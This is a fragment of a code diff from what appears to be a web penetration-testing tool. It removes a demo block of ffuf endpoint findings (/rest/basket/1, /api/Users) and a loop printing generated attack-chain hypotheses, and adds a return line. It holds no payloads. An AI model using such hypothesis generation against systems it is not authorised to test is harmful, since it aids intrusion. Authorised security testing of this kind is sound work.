-         "severity": "info", "detail": "status=200"},
-        {"type": "endpoint", "value": "/rest/basket/1", "source": "ffuf",
-         "severity": "info", "detail": "status=401"},
-        {"type": "hidden_endpoint", "value": "/api/Users", "source": "ffuf",
-         "severity": "info", "detail": "status=401"},
-    ]
-    for h in generate_hypotheses(sample_findings):
-        print(f"[{h.chain_type}] confidence={h.confidence:.2f} "
-              f"source={h.source} {h.reasoning[:70]}")
-        for s in h.steps:
-            print(f"   {s.get('method')} {s.get('path')}")
+    return deterministic + hypotheses
